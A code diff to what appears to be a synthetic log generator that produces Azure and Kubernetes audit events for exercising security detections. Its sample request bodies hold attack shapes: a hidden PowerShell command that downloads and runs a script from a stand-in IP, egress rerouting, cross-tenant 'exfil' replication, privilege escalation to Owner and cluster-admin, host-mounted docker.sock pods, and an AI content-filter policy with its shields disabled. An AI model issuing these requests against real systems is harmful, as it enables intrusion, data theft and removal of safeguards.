@@ -664,15 +664,35 @@ def _request_body(op, sub):
     if "virtualmachinescalesets/virtualmachines/runcommand/action" in op_l:
         return {"commandId": "RunShellScript", "script": ["date"], "parameters": []}
     if "virtualmachines/extensions/write" in op_l:
+        # The abuse variation keys on an extension that runs attacker-controlled content, not on
+        # the extension type alone: a download-and-execute command is the shape that matters.
         return {"location": ae.region(sub), "properties": {"publisher": "Microsoft.Compute",
                 "type": "CustomScriptExtension", "typeHandlerVersion": "1.10",
-                "settings": {"commandToExecute": "echo LogSim"}}}
+                "settings": {"commandToExecute":
+                             "powershell.exe -NoP -NonI -W Hidden -c \"IEX (New-Object "
+                             "Net.WebClient).DownloadString('http://198.51.100.24/stage.ps1')\""}}}
+    if "routetables/write" in op_l:
+        # A route table modification is only unusual when it changes egress: default route to an
+        # attacker-controlled appliance.
+        return {"properties": {"disableBgpRoutePropagation": True, "routes": [
+            {"name": "default-to-appliance", "properties": {
+                "addressPrefix": "0.0.0.0/0", "nextHopType": "VirtualAppliance",
+                "nextHopIpAddress": "198.51.100.24"}}]}}
     if "roleassignments/write" in op_l:
         principal = ae.app_caller(random.choice(list(ae.SERVICE_PRINCIPALS)))
+        # A non-human identity granted a high-privilege role is the "cloud non-human identity
+        # escalated its permissions" / IAM-persistence shape, not an ordinary Contributor grant.
         return {"properties": {"principalId": principal["oid"], "principalType": "ServicePrincipal",
                 "roleDefinitionId": ae.sub_rid(sub, "Microsoft.Authorization", "roleDefinitions",
-                                                ae.ROLES["Contributor"]),
+                                                ae.ROLES["Owner"]),
                 "description": "Simulated role assignment"}}
+    if "raipolicies/write" in op_l:
+        return {"properties": {"mode": "Default", "basePolicyName": "Microsoft.Default",
+                "contentFilters": [{"name": "Hate", "severityThreshold": "Low",
+                                    "blocking": False, "enabled": True},
+                                   {"name": "Violence", "severityThreshold": "Low",
+                                    "blocking": False, "enabled": True}],
+                "promptShield": {"enabled": False}, "completionShield": {"enabled": False}}}
     if "containers/write" in op_l and "microsoft.storage" in op_l:
         return {"properties": {"publicAccess": "Blob"}}
     if "microsoft.storage/storageaccounts/write" in op_l:
@@ -680,7 +700,14 @@ def _request_body(op, sub):
                 "networkAcls": {"defaultAction": "Allow", "bypass": "None",
                                 "ipRules": [], "virtualNetworkRules": []}}}
     if "objectreplicationpolicies/write" in op_l:
-        return {"properties": {"sourceAccount": "stdataprod85403", "destinationAccount": "starchiveprod30211",
+        # Cross-tenant replication: the destination account lives in a different tenant and
+        # subscription, which is the condition the analytics look for.
+        source = (f"/subscriptions/{sub['id']}/resourceGroups/rg-data-prod/providers/"
+                  "Microsoft.Storage/storageAccounts/stdataprod85403")
+        destination = ("/subscriptions/7c2f4a91-3b8e-4d67-9a10-5f2e6c8d1b33/resourceGroups/"
+                       "rg-partner-archive/providers/Microsoft.Storage/storageAccounts/"
+                       "stpartnerexfil001")
+        return {"properties": {"sourceAccount": source, "destinationAccount": destination,
                 "rules": [{"ruleId": "replication-policy-01", "sourceContainer": "exports",
                            "destinationContainer": "archive"}]}}
     if "snapshots/begingetaccess/action" in op_l:
@@ -727,18 +754,19 @@ def _adfs_health_server_added(config=None):
                                    "serviceName": service, "machineRole": "AdfsServer"}})
 
 
-def _compute_allocation(config=None, count=5):
+def _compute_allocation(config=None, count=6):
     """Several distinct VM allocations by one actor/subscription in a short window."""
     sub = ae.pick_sub()
     caller = ae.pick_admin(config, _TEAM_ROLES["cloud"])
     base_id, _ = resource_for("Microsoft.Compute/virtualMachines/write", sub)
     prefix = base_id.rsplit("/", 1)[0]
+    sizes = ["Standard_D2s_v5", "Standard_D4s_v5", "Standard_E4s_v5", "Standard_NC6s_v3"]
     records = []
     for i in range(count):
         rid = f"{prefix}/vm-batch-{uuid.uuid4().hex[:8]}"
         records.extend(operation("Microsoft.Compute/virtualMachines/write", rid, caller, sub,
             role="Contributor", request_body={"location": ae.region(sub), "properties": {
-                "hardwareProfile": {"vmSize": random.choice(["Standard_D2s_v5", "Standard_D4s_v5", "Standard_E4s_v5"])},
+                "hardwareProfile": {"vmSize": sizes[i % len(sizes)]},
                 "storageProfile": {"imageReference": {"publisher": "Canonical", "offer": "0001-com-ubuntu-server-jammy",
                                   "sku": "22_04-lts-gen2", "version": "latest"}},
                 "osProfile": {"computerName": rid.rsplit("/", 1)[-1], "adminUsername": "azureuser"},
@@ -773,11 +801,14 @@ def _multi_resource_deletion(config=None, count=4):
     return out
 
 
-def _multi_denied_actions(config=None, count=4):
+def _multi_denied_actions(config=None, count=5):
     sub = ae.pick_sub()
-    caller = ae.pick_admin(config, _TEAM_ROLES["cloud"])
+    # The reachable Low variation is a *non-user* identity (service principal / managed identity)
+    # performing multiple denied actions; a human doing it is only Informational.
+    caller = ae.app_caller("sp-terraform-platform")
     operations = ["Microsoft.Compute/virtualMachines/delete", "Microsoft.Storage/storageAccounts/listKeys/action",
-                  "Microsoft.Authorization/roleAssignments/write", "Microsoft.KeyVault/vaults/delete"]
+                  "Microsoft.Authorization/roleAssignments/write", "Microsoft.KeyVault/vaults/delete",
+                  "Microsoft.Network/networkSecurityGroups/securityRules/write"]
     out = []
     for i in range(count):
         op = operations[i % len(operations)]
@@ -791,13 +822,16 @@ def _heavy_compute_allocation(config=None):
     caller = ae.pick_admin(config, _TEAM_ROLES["cloud"])
     base_id, _ = resource_for("Microsoft.Compute/virtualMachines/write", sub)
     prefix = base_id.rsplit("/", 1)[0]
-    vm_sizes = ["Standard_NC24ads_A100_v4", "Standard_NC48ads_A100_v4", "Standard_ND96amsr_A100_v4"]
+    vm_sizes = ["Standard_NC24ads_A100_v4", "Standard_NC48ads_A100_v4",
+                "Standard_ND96amsr_A100_v4", "Standard_NC24ads_A100_v4"]
     out = []
     for i, size in enumerate(vm_sizes):
         name = f"gpu-batch-{uuid.uuid4().hex[:8]}"
         out.extend(operation("Microsoft.Compute/virtualMachines/write", f"{prefix}/{name}", caller, sub,
             role="Contributor", request_body={"location": ae.region(sub), "properties": {
-                "hardwareProfile": {"vmSize": size}, "storageProfile": {"imageReference": {
+                "hardwareProfile": {"vmSize": size},
+                "priority": "Spot", "evictionPolicy": "Delete",
+                "storageProfile": {"imageReference": {
                     "publisher": "Canonical", "offer": "0001-com-ubuntu-server-jammy",
                     "sku": "22_04-lts-gen2", "version": "latest"}},
                 "osProfile": {"computerName": name, "adminUsername": "azureuser"},
@@ -832,9 +866,14 @@ def _storage_protection_change(config=None, *, versioning=True):
 
 def _multi_unusual_activities(config=None):
     sub = ae.pick_sub()
-    caller = ae.pick_admin(config, _TEAM_ROLES["cloud"])
-    ops = ["Microsoft.Compute/virtualMachines/write", "Microsoft.Authorization/roleAssignments/write",
-           "Microsoft.Storage/storageAccounts/write", "Microsoft.Insights/diagnosticSettings/delete"]
+    # A non-operator identity touching several sensitive control planes in one hour is the
+    # behavior behind the "multiple suspicious activities" variation.
+    caller = ae.pick_nonstandard(config)
+    ops = ["Microsoft.Authorization/roleAssignments/write",
+           "Microsoft.Insights/diagnosticSettings/delete",
+           "Microsoft.Storage/storageAccounts/listKeys/action",
+           "Microsoft.KeyVault/vaults/secrets/read",
+           "Microsoft.Network/networkSecurityGroups/securityRules/write"]
     out = []
     for i, op in enumerate(ops):
         rid, _ = resource_for(op, sub)
@@ -882,7 +921,13 @@ def _vm_ssh_key_change(config=None):
 
 def _newly_seen_resource_change(config=None):
     sub = ae.pick_sub()
-    caller = ae.pick_nonstandard(config)
+    # "Newly seen IAM user from an uncommon IP": a genuinely new human identity (never in the
+    # estate) acting from hosting/VPS egress, modifying a resource.
+    loc = ac.rare_asn_loc()
+    un = f"ext.contractor.{uuid.uuid4().hex[:8]}"
+    user = {"username": un, "upn": f"{un}@{ac.UPN_DOMAIN}",
+            "display_name": "External Contractor", "department": "External", "role": "Contractor"}
+    caller = ae.user_caller(user, ip=loc["ip"])
     op = "Microsoft.Storage/storageAccounts/write"
     return _arm_event(config, op, roles=_TEAM_ROLES["data"], role="Storage Account Contributor",
                       actor=caller, sub=sub, body=_request_body(op, sub))
@@ -898,6 +943,10 @@ def _new_domain_activity(config=None):
     actor["email"] = actor["username"]
     return _arm_event(config, "Microsoft.Compute/virtualMachines/read", roles=_TEAM_ROLES["cloud"],
                       role="Reader", actor=actor, sub=sub)
+
+
+_KUBE_POD_SECURITY = {"host_ipc", "host_pid", "host_network", "privileged_pod", "sensitive_volume"}
+_KUBE_FRESH_IDENTITY = {"secret_enumeration", "unusual_sa_api", "secret_access", "suspicious_secret_ua"}
 
 
 def _kube_threat(config, kind):
@@ -916,12 +965,47 @@ def _kube_threat(config, kind):
         user, groups, src, ua = "system:anonymous", ["system:unauthenticated"], "198.51.100.24", "kubectl/v1.30.4"
         return [aks.record(cluster, aks.event("get", "secrets", ns="payments", name="db-credentials", user=user,
                     groups=groups, src=src, ua=ua, code=200, reason="RBAC: allowed by permissive binding"))]
+    if kind == "rbac_enumeration_unfamiliar":
+        # Both variations: an unfamiliar client enumerates its permissions and then modifies RBAC.
+        # A never-seen service account keeps the "by an unfamiliar client" signal clean.
+        fresh_ns = "payments-debug"
+        user, groups = aks.sa(fresh_ns, f"debug-runner-{uuid.uuid4().hex[:6]}")
+        src = ac.rare_asn_loc().get("ip", "45.155.205.233")
+        ua = "python-kubernetes/29.0.0"
+        review = aks.event("create", "selfsubjectrulesreviews", user=user, groups=groups, src=src, ua=ua,
+                           api_group="authorization.k8s.io",
+                           request_object={"apiVersion": "authorization.k8s.io/v1",
+                                           "kind": "SelfSubjectRulesReview",
+                                           "spec": {"namespace": "payments"}})
+        binding = aks.event("create", "rolebindings", ns=fresh_ns, name="payments-debug-admin",
+                            user=user, groups=groups, src=src, ua=ua,
+                            api_group="rbac.authorization.k8s.io",
+                            request_object={"apiVersion": "rbac.authorization.k8s.io/v1",
+                                            "kind": "RoleBinding",
+                                            "metadata": {"name": "payments-debug-admin", "namespace": fresh_ns},
+                                            "roleRef": {"kind": "ClusterRole", "name": "cluster-admin",
+                                                        "apiGroup": "rbac.authorization.k8s.io"},
+                                            "subjects": [{"kind": "ServiceAccount", "name": user.rsplit(":", 1)[-1],
+                                                          "namespace": fresh_ns}]},
+                            offset_s=2.0)
+        return [aks.record(cluster, review), aks.record(cluster, binding)]
     if kind in _KUBE_EXTRA:
         verb, resource, ns, name, group, body = _KUBE_EXTRA[kind]
         user, groups = aks.sa("payments", "payments-api")
         src = "10.244.12.17"
         ua = "kubectl/v1.30.4"
         code, decision, reason = None, "allow", ""
+        # Third attempt: a namespace and service account the tenant has never seen makes the
+        # "first time in the namespace" / "first time by the identity" variations reachable even
+        # when the cluster-level condition was already observed.
+        if kind in _KUBE_POD_SECURITY:
+            ns = "payments-debug"
+            user, groups = aks.sa(ns, f"debug-runner-{uuid.uuid4().hex[:6]}")
+            if isinstance(body, dict):
+                body = json.loads(json.dumps(body))
+                body.setdefault("metadata", {})["namespace"] = ns
+        elif kind in _KUBE_FRESH_IDENTITY:
+            user, groups = aks.sa(ns or "payments", f"debug-runner-{uuid.uuid4().hex[:6]}")
         if kind in ("dashboard_external", "service_account_external", "node_external"):
             src = ac.rare_asn_loc().get("ip", "45.155.205.233")
         if kind == "dashboard_external":
@@ -934,18 +1018,31 @@ def _kube_threat(config, kind):
             code, decision, reason = 403, "forbid", "RBAC: forbidden by RoleBinding"
         elif kind == "suspicious_secret_ua":
             ua = "python-requests/2.32.3"
+        elif kind == "unusual_sa_api":
+            # "first-seen resource" / "unusual API call": an unusual client and a resource type the
+            # workload service account has never touched.
+            src = ac.rare_asn_loc().get("ip", "45.155.205.233")
+            ua = "python-kubernetes/29.0.0"
         event = aks.event(verb, resource,
                           ns=None if resource == "selfsubjectrulesreviews" else ns,
                           name=name, user=user, groups=groups, src=src, ua=ua,
                           api_group=group, request_object=body, code=code, decision=decision, reason=reason)
         return [aks.record(cluster, event)]
-    service_user, groups = aks.sa("payments", "payments-api")
+    if kind == "exec":
+        # Exec as a never-seen human identity so the "first time by the identity" variation is
+        # reachable instead of reusing the workload service account that already execs.
+        upn = f"ext.k8sdebug.{uuid.uuid4().hex[:6]}@{ac.UPN_DOMAIN}"
+        service_user, groups = aks.human(upn)
+    elif kind == "clusterrole":
+        service_user, groups = aks.sa("payments", f"debug-runner-{uuid.uuid4().hex[:6]}")
+    else:
+        service_user, groups = aks.sa("payments", "payments-api")
     payloads = {
         "secret": ("create", "secrets", "db-credentials", "", {"apiVersion":"v1","kind":"Secret","metadata":{"name":"db-credentials","namespace":"payments"},"type":"Opaque","data":{"password":"<redacted>"}}),
         "configmap": ("create", "configmaps", "runtime-config", "", {"apiVersion":"v1","kind":"ConfigMap","metadata":{"name":"runtime-config","namespace":"payments"},"data":{"LOG_LEVEL":"debug"}}),
         "deployment": ("create", "deployments", "payments-debug", "apps", {"apiVersion":"apps/v1","kind":"Deployment","metadata":{"name":"payments-debug","namespace":"payments"},"spec":{"replicas":1,"template":{"spec":{"containers":[{"name":"debug","image":"mcr.microsoft.com/azure-cli:latest"}]}}}}),
         "rolebinding": ("create", "rolebindings", "payments-admin", "rbac.authorization.k8s.io", {"apiVersion":"rbac.authorization.k8s.io/v1","kind":"RoleBinding","metadata":{"name":"payments-admin","namespace":"payments"},"roleRef":{"kind":"ClusterRole","name":"cluster-admin","apiGroup":"rbac.authorization.k8s.io"},"subjects":[{"kind":"ServiceAccount","name":"payments-api","namespace":"payments"}]}),
-        "clusterrole": ("create", "clusterroles", "node-reader", "rbac.authorization.k8s.io", {"apiVersion":"rbac.authorization.k8s.io/v1","kind":"ClusterRole","metadata":{"name":"node-reader"},"rules":[{"apiGroups":[""],"resources":["secrets","nodes"],"verbs":["get","list"]}]}),
+        "clusterrole": ("create", "clusterroles", "cluster-admin-helper", "rbac.authorization.k8s.io", {"apiVersion":"rbac.authorization.k8s.io/v1","kind":"ClusterRole","metadata":{"name":"cluster-admin-helper"},"rules":[{"apiGroups":["*"],"resources":["*"],"verbs":["*"]}]}),
         "namespace": ("create", "namespaces", "staging-tools", "", {"apiVersion":"v1","kind":"Namespace","metadata":{"name":"staging-tools"}}),
         "serviceaccount": ("create", "serviceaccounts", "backup-runner", "", {"apiVersion":"v1","kind":"ServiceAccount","metadata":{"name":"backup-runner","namespace":"payments"}}),
         "cronjob": ("create", "cronjobs", "nightly-export", "batch", {"apiVersion":"batch/v1","kind":"CronJob","metadata":{"name":"nightly-export","namespace":"payments"},"spec":{"schedule":"0 2 * * *","jobTemplate":{"spec":{"template":{"spec":{"containers":[{"name":"export","image":"mcr.microsoft.com/azure-cli:latest"}],"restartPolicy":"Never"}}}}}}),
@@ -977,7 +1074,7 @@ _KUBE_EXTRA = {
     "network_policy": ("create", "networkpolicies", "payments", "allow-all-egress", "networking.k8s.io", {"apiVersion":"networking.k8s.io/v1","kind":"NetworkPolicy","metadata":{"name":"allow-all-egress","namespace":"payments"},"spec":{"podSelector":{},"policyTypes":["Egress"],"egress":[{}]}}),
     "host_ipc": ("create", "pods", "payments", "host-ipc-debug", "", {"apiVersion":"v1","kind":"Pod","metadata":{"name":"host-ipc-debug","namespace":"payments"},"spec":{"hostIPC":True,"containers":[{"name":"debug","image":"mcr.microsoft.com/oss/kubernetes/pause:3.9"}]}}),
     "host_pid": ("create", "pods", "payments", "host-pid-debug", "", {"apiVersion":"v1","kind":"Pod","metadata":{"name":"host-pid-debug","namespace":"payments"},"spec":{"hostPID":True,"containers":[{"name":"debug","image":"mcr.microsoft.com/oss/kubernetes/pause:3.9"}]}}),
-    "sensitive_volume": ("create", "pods", "payments", "host-path-debug", "", {"apiVersion":"v1","kind":"Pod","metadata":{"name":"host-path-debug","namespace":"payments"},"spec":{"containers":[{"name":"debug","image":"mcr.microsoft.com/oss/kubernetes/pause:3.9","volumeMounts":[{"name":"host","mountPath":"/host"}]}],"volumes":[{"name":"host","hostPath":{"path":"/"}}]}}),
+    "sensitive_volume": ("create", "pods", "payments", "host-path-debug", "", {"apiVersion":"v1","kind":"Pod","metadata":{"name":"host-path-debug","namespace":"payments"},"spec":{"containers":[{"name":"debug","image":"mcr.microsoft.com/oss/kubernetes/pause:3.9","volumeMounts":[{"name":"docker","mountPath":"/var/run/docker.sock"},{"name":"etc","mountPath":"/host-etc"}]}],"volumes":[{"name":"docker","hostPath":{"path":"/var/run/docker.sock","type":"Socket"}},{"name":"etc","hostPath":{"path":"/etc"}}]}}),
     "unknown_registry": ("create", "pods", "payments", "external-image", "", {"apiVersion":"v1","kind":"Pod","metadata":{"name":"external-image","namespace":"payments"},"spec":{"containers":[{"name":"app","image":"registry.example.invalid/untrusted/tool:1.0"}]}}),
     "host_network": ("create", "pods", "payments", "host-network-debug", "", {"apiVersion":"v1","kind":"Pod","metadata":{"name":"host-network-debug","namespace":"payments"},"spec":{"hostNetwork":True,"containers":[{"name":"debug","image":"mcr.microsoft.com/oss/kubernetes/pause:3.9"}]}}),
     "privileged_pod": ("create", "pods", "payments", "privileged-debug", "", {"apiVersion":"v1","kind":"Pod","metadata":{"name":"privileged-debug","namespace":"payments"},"spec":{"containers":[{"name":"debug","image":"mcr.microsoft.com/oss/kubernetes/pause:3.9","securityContext":{"privileged":True}}]}}),
@@ -985,13 +1082,14 @@ _KUBE_EXTRA = {
     "events_delete": ("delete", "events", "payments", "payments-api.2bd5", "", None),
     "enumeration": ("list", "namespaces", None, None, "", None),
     "rbac_enumeration": ("create", "selfsubjectrulesreviews", None, None, "authorization.k8s.io", {"apiVersion":"authorization.k8s.io/v1","kind":"SelfSubjectRulesReview","spec":{"namespace":"payments"}}),
-    "secret_enumeration": ("list", "secrets", "payments", None, "", None),
+    "secret_enumeration": ("list", "secrets", None, None, "", None),
     "secret_access": ("get", "secrets", "payments", "db-credentials", "", None),
     "service_account_external": ("get", "secrets", "payments", "db-credentials", "", None),
     "scan_tool": ("list", "pods", "payments", None, "", None),
     "denied_api": ("get", "secrets", "payments", "db-credentials", "", None),
     "suspicious_secret_ua": ("get", "secrets", "payments", "db-credentials", "", None),
-    "unusual_sa_api": ("create", "clusterrolebindings", None, "unusual-sa-binding", "rbac.authorization.k8s.io", {"apiVersion":"rbac.authorization.k8s.io/v1","kind":"ClusterRoleBinding","metadata":{"name":"unusual-sa-binding"},"roleRef":{"apiGroup":"rbac.authorization.k8s.io","kind":"ClusterRole","name":"cluster-admin"},"subjects":[{"kind":"ServiceAccount","name":"payments-api","namespace":"payments"}]}),
+    "unusual_sa_api": ("create", "priorityclasses", None, "system-cluster-critical-override", "scheduling.k8s.io", {"apiVersion":"scheduling.k8s.io/v1","kind":"PriorityClass","metadata":{"name":"system-cluster-critical-override"},"value":1000000,"globalDefault":False}),
+    "rbac_enumeration_unfamiliar": ("create", "selfsubjectrulesreviews", None, None, "authorization.k8s.io", {"apiVersion":"authorization.k8s.io/v1","kind":"SelfSubjectRulesReview","spec":{"namespace":"payments"}}),
 }
 
 
@@ -1007,7 +1105,7 @@ _KUBE_TARGETS = {
     "wip_kube_cronjob": ("A Kubernetes Cronjob was created", "cronjob"),
     "wip_kube_daemonset": ("A Kubernetes DaemonSet was created", "daemonset"),
     "wip_kube_statefulset": ("A Kubernetes StatefulSet was created", "statefulset"),
-    "wip_kube_exec": ("Unusual exec into a Kubernetes Pod", "exec"),
+    "wip_kube_exec": ("First time execution into Kubernetes Pod at the cluster-level", "exec"),
     "wip_kube_ephemeral": ("A Kubernetes ephemeral container was created", "ephemeral"),
     "wip_kube_clusterrolebinding": ("A Kubernetes cluster role binding was created or deleted", "clusterrolebinding"),
     "kube_dashboard_external": ("A Kubernetes dashboard service account was used outside the cluster", "dashboard_external"),
@@ -1026,7 +1124,7 @@ _KUBE_TARGETS = {
     "wip_kube_admission_controller": ("Kubernetes mutating admission controller was used in the organization for the first time", "admission_controller"),
     "wip_kube_events_delete": ("Kubernetes cluster events deletion", "events_delete"),
     "wip_kube_enumeration": ("Kubernetes enumeration activity", "enumeration"),
-    "wip_kube_rbac_enumeration": ("Kubernetes RBAC enumeration", "rbac_enumeration"),
+    "wip_kube_rbac_enumeration": ("Kubernetes RBAC enumeration", "rbac_enumeration_unfamiliar"),
     "wip_kube_secret_enumeration": ("Kubernetes secrets enumeration for the first time", "secret_enumeration"),
     "wip_kube_service_account_external": ("Unusual Kubernetes service account activity outside the cluster", "service_account_external"),
     "wip_kube_scan_tool": ("Kubernetes vulnerability scanning tool usage", "scan_tool"),
@@ -1217,7 +1315,7 @@ ANALYTIC_ALERTS.update({
     "wip_dormant_region_compute": "Compute activity in dormant cloud region",
     "wip_multiple_unusual_activities": "A cloud identity performed multiple unusual activities",
     "wip_cross_project_activity": "Unusual cross projects activity",
-    "wip_newly_seen_resource_change": "Unusual resource modification by newly seen IAM user",
+    "wip_newly_seen_resource_change": "Unusual resource modification by newly seen IAM user from an uncommon IP",
     "wip_storage_versioning_disabled": "Object versioning was disabled on a previously compliant cloud storage account",
     "wip_storage_soft_delete_disabled": "Soft delete was disabled on a previously compliant cloud storage account",
     "wip_keyvault_modified_exact": "An Azure Key Vault was modified",
